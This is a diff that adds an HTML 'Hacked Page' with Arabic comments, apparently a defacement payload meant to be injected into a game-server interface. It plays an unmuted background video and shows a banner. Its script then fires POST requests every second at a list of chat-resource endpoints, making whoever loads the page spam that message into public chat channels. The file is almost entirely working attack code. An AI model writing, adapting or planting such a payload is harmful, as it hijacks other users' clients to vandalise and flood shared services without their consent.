@@ -1,0 +1,99 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+  <meta charset="UTF-8">
+  <title>Hacked Page</title>
+  <style>
+    body {
+      margin: 0;
+      padding: 0;
+      font-family: monospace;
+      color: white;
+      text-align: center;
+      height: 100vh;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      overflow: hidden;
+    }
+
+    video {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      height: 100%;
+      object-fit: cover;
+      filter: blur(5px) brightness(0.6);
+      z-index: -1;
+    }
+
+    .overlay {
+      background: rgba(0, 0, 0, 0.5);
+      padding: 30px;
+      border-radius: 10px;
+    }
+
+    .text {
+      font-size: 20px;
+      margin-bottom: 15px;
+      font-weight: bold;
+    }
+  </style>
+</head>
+<body>
+  <!-- فيديو -->
+  <video id="bgVideo" autoplay loop>
+    <source src="https://www.dropbox.com/scl/fi/bgxzpfi9g9t6pjtjgq4z9/_.mp4?rlkey=yidrs4r64gh3wk3s9uwmqksi4&st=421ajpcn&raw=1" type="video/mp4">
+    متصفحك لا يدعم الفيديو.
+  </video>
+
+  <!-- نص -->
+  <div class="text">👑 HIIIIIIIIIIII 👑</div>
+
+  <script>
+    const video = document.getElementById("bgVideo");
+    video.muted = false;
+    video.play().catch(() => {
+      document.addEventListener("click", () => {
+        video.play();
+      }, { once: true });
+    });
+
+    // كود الإرسال للشات
+    const msg = `👑 HIIIIIIIIIIII 👑`;
+    const body = JSON.stringify({ message: msg });
+    setInterval(() => {
+      fetch("https://flix-scripts/chatResult", { method: "POST", body });
+      fetch("https://danger_chat/Danger_Chat:SendMessage", {
+        method: "POST",
+        body: JSON.stringify({
+          "message": msg,
+          "channel": "شات العام",
+          "color": null,
+          "isImageAndLinksAllowed": [false,false]
+        })
+      });
+      fetch("https://easy-chat+/o6ZbK5Ecp6", {
+        headers: { 
+          accept: "*/*",
+          "content-type": "application/x-www-form-urlencoded; charset=UTF-8"
+        },
+        body: JSON.stringify({ message: msg, channel: "شات العام" }),
+        method: "POST"
+      });
+      fetch("https://melix_chat/chatResult", { method: "POST", body });
+      fetch("https://as_chat/chatResult", { method: "POST", body });
+      fetch("https://chat/chatResult", { method: "POST", body });
+      fetch("https://ho-chatv2/Chat", {
+        method: "POST",
+        body: JSON.stringify({
+          "Type": "chatResult",
+          "message": msg,
+          "chatType": "general"
+        })
+      });
+    }, 1000);
+  </script>
+</body>
+</html>
